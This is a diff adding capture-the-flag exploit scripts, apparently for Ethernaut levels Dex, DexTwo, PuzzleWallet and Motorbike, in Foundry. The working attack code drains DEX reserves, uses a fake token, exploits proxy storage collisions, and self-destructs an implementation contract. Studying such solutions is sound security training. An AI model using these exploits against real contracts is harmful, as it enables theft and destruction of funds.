@@ -770,11 +770,49 @@ function run() external {
 
 /*
 Exploit logic:
-
+The DEX calculates swap amounts using the ratio of its token reserves.
+By repeatedly swapping between token1 and token2, we manipulate this
+reserve ratio to receive increasingly large amounts of the opposite token.
+We dynamically read the player's balances and DEX reserves after each
+swap and use the available balance to continue swapping until one of
+the DEX's token reserves reaches zero.
 
 Platform exploit snippet:
 
+function run() external {
+    vm.startBroadcast(PLAYER_PRIVATE_KEY);
 
+    address token1 = dexInstance.token1();
+    address token2 = dexInstance.token2();
+
+    address player = vm.addr(PLAYER_PRIVATE_KEY);
+
+    IERC20Like(token1).approve(address(dexInstance), type(uint256).max);
+    IERC20Like(token2).approve(address(dexInstance), type(uint256).max);
+
+    while (
+        IERC20Like(token1).balanceOf(address(dexInstance)) > 0 &&
+        IERC20Like(token2).balanceOf(address(dexInstance)) > 0
+    ) {
+        uint256 balance1 = IERC20Like(token1).balanceOf(player);
+        uint256 reserve1 = IERC20Like(token1).balanceOf(address(dexInstance));
+
+        if (balance1 > 0) {
+            uint256 amount = balance1 < reserve1 ? balance1 : reserve1;
+            dexInstance.swap(token1, token2, amount);
+        }
+
+        uint256 balance2 = IERC20Like(token2).balanceOf(player);
+        uint256 reserve2 = IERC20Like(token2).balanceOf(address(dexInstance));
+
+        if (balance2 > 0 && reserve2 > 0) {
+            uint256 amount = balance2 < reserve2 ? balance2 : reserve2;
+            dexInstance.swap(token2, token1, amount);
+        }
+    }
+
+    vm.stopBroadcast();
+}
 */
 
 // ==================================================
@@ -783,11 +821,42 @@ Platform exploit snippet:
 
 /*
 Exploit logic:
-
+DexTwo does not validate whether the input token is one of its listed tokens.
+Deploy a fake token with a balance of 1 at the DEX and 3 at the player address.
+Its manipulated balance makes the swap formula return the entire reserve of
+either listed token. Swap 1 fake token for token1, then 2 fake tokens for
+token2, draining both reserves.
 
 Platform exploit snippet:
 
+contract HelperContract { 
 
+    mapping(address => uint256) public balanceOf;
+
+    constructor(address dex, address player) {
+        balanceOf[dex] = 1;
+        balanceOf[player] = 3;
+    }
+
+    function transferFrom(address from, address to, uint256 amount) external returns (bool) {
+        balanceOf[from] -= amount;
+        balanceOf[to] += amount;
+        return true;
+    }
+}
+
+function run() external { 
+    vm.startBroadcast(PLAYER_PRIVATE_KEY); 
+
+    HelperContract helper = new HelperContract(address(dexTwoInstance), PLAYER_ADDRESS);
+    address token1 = dexTwoInstance.token1();
+    address token2 = dexTwoInstance.token2();
+    
+    dexTwoInstance.swap(address(helper), token1, 1);
+    dexTwoInstance.swap(address(helper), token2, 2);
+    
+    vm.stopBroadcast(); 
+}
 */
 
 // ==================================================
@@ -796,11 +865,45 @@ Platform exploit snippet:
 
 /*
 Exploit logic:
-
+1. Call proposeNewAdmin() on the proxy to overwrite slot 0, which is also
+   the wallet's owner slot. This makes the player the wallet owner.
+2. Add the player to the whitelist.
+3. Use nested multicall() to bypass the single-deposit restriction.
+   Each nested call has its own local deposited variable, allowing the
+   same msg.value to be credited twice.
+4. Withdraw the actual ETH from the proxy using the inflated internal balance.
+5. Call setMaxBalance() with the player's address. Since slot 1 is shared
+   with the proxy's admin variable, this makes the player the proxy admin.
 
 Platform exploit snippet:
 
+function run() external { 
+    vm.startBroadcast(PLAYER_PRIVATE_KEY); 
 
+    address(puzzleWalletInstance).call(abi.encodeWithSignature("proposeNewAdmin(address)",PLAYER_ADDRESS));
+    
+    puzzleWalletInstance.addToWhitelist(PLAYER_ADDRESS);
+
+    bytes[] memory depositData = new bytes[](1);
+
+    depositData[0] = abi.encodeWithSelector(puzzleWalletInstance.deposit.selector);
+
+    bytes[] memory multicallData = new bytes[](2);
+
+    multicallData[0] = abi.encodeWithSelector(puzzleWalletInstance.deposit.selector);
+
+    multicallData[1] = abi.encodeWithSelector(puzzleWalletInstance.multicall.selector, depositData);
+
+    puzzleWalletInstance.multicall{value: 0.001 ether}(multicallData);
+
+    uint256 amountToWithdraw = address(puzzleWalletInstance).balance;
+    
+    puzzleWalletInstance.execute(PLAYER_ADDRESS, amountToWithdraw, "");
+
+    puzzleWalletInstance.setMaxBalance(uint256(uint160(PLAYER_ADDRESS)));
+    
+    vm.stopBroadcast(); 
+}
 */
 
 // ==================================================
@@ -809,11 +912,37 @@ Platform exploit snippet:
 
 /*
 Exploit logic:
-
+1. Read the Engine address from the Motorbike proxy's EIP-1967 implementation slot.
+2. Call initialize() directly on Engine. Its own storage is uninitialized,
+   allowing the player to become the upgrader.
+3. Deploy a contract whose runtime bytecode executes SELFDESTRUCT.
+4. Call upgradeToAndCall() directly on Engine, passing the killer contract
+   and non-empty calldata.
+5. Engine delegatecalls the killer, causing SELFDESTRUCT to execute in
+   Engine's context and destroy its code under pre-Cancun EVM behavior.
+   The proxy still points to Engine, but Engine can no longer execute.
 
 Platform exploit snippet:
 
+function run() external { 
+    vm.startBroadcast(PLAYER_PRIVATE_KEY); 
+    
+    bytes32 IMPLEMENTATION_SLOT = 0x360894a13ba1a3210667c828492db98dca3e2076cc3735a920a3ca505d382bbc;
 
+    address engine = address(uint160(uint256(vm.load(address(motorbikeInstance), IMPLEMENTATION_SLOT))));
+
+   engine.call(abi.encodeWithSignature("initialize()"));
+   
+   bytes memory initCode = hex"6016600c60003960166000f3730000000000000000000000000000000000000000ff"; 
+   address killer;
+    assembly {
+        killer := create(0, add(initCode, 0x20), mload(initCode))
+    }
+
+   engine.call(abi.encodeWithSignature("upgradeToAndCall(address,bytes)", killer, hex"00"));
+    
+    vm.stopBroadcast(); 
+}
 */
 
 // ==================================================
